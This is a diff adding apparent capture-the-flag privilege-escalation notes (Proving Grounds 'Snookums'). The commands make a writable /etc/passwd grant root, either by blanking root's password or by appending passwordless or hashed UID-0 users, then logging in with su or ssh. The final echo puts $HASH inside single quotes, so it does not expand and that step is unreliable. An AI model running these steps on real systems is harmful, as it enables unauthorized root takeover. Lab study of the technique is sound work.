@@ -33,5 +33,22 @@ Snookums (PG): If we somehow found that we have write permission to `/etc/passwd
 
 With Vim / Nano and ssh access:
 ```
-#Simply take out the x 
+#Simply take out the x in the second column of root entry
+Example: root::0:0:root:/root:/bin/sh
+su root
+```
+Without Vim / Nano, or in simple revshell:
+```
+tail -c1 /etc/passwd | od -c
+echo 'lux::0:0:lux:/root:/bin/sh' >> /etc/passwd
+tail -1 /etc/passwd
+su lux
+```
+If for some reason, we need ssh in as that user:
+```
+HASH=$(openssl passwd -1 -salt xyz 'applesauce')
+tail -c1 /etc/passwd | od -c
+echo 'lux:$HASH:0:0:lux:/root:/bin/sh' >> /etc/passwd
+tail -1 /etc/passwd
+ssh lux@<targetip> / su lux #When prompted
 ```
